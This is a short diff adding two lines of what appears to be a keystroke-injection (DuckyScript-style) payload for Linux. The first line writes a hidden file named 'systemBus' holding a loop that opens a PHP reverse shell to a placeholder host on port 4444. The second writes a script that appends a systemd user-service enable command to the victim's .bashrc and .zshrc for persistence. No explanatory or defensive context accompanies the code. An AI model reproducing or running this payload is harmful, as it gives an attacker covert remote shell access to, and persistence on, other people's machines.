@@ -1,0 +1,2 @@
+STRING echo -e "while :\ndo\n\tping -c 5 0.0.0.0\n\tif [ $? -eq 0 ]; then\n\t\tphp -r '\$sock=fsockopen(\"0.0.0.0\",4444);exec("\"/bin/sh -i "<&3 >&3 2>&3"\"");'\n\tfi\ndone" >  /var/tmp/.system/systemBus
+STRING echo -e "ls -a | grep 'zshrc' &> /dev/null\nif [ $? = 0 ]; then\n\techo systemctl --user enable --now systemBUS.service >> ~/.zshrc\nfi\n\nls -a | grep 'bashrc' &> /dev/null\nif [ $? = 0 ]; then\n\techo systemctl --user enable --now systemBUS.service >> ~/.bashrc\nfi\n\n" > ~/tmmmp
